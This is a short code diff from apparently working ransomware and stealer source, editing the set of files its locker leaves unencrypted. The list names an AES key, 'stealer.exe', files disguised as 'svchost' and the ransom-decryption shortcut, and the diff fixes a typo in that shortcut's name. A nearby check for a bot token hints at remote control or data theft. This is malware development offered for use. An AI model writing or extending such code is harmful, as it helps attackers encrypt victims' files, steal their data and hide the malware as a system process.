@@ -70,9 +70,9 @@ LOCKER_SKIP_DIRS = {
 }
 LOCKER_PROTECTED = {
     "aes.key", "stealer.exe", "python.exe", "pythonw.exe",
-    "svchost.exe", "svchost.dat", "svchost.code", "decrypt.py", "DECRYPR.lnk"
+    "svchost.exe", "svchost.dat", "svchost.code",
+    "decrypt.py", "DECRYPT.lnk", "decrypt.ico", "DECRYPT.ico"
 }
-
 
 def validate():
     if not BOT_TOKEN:
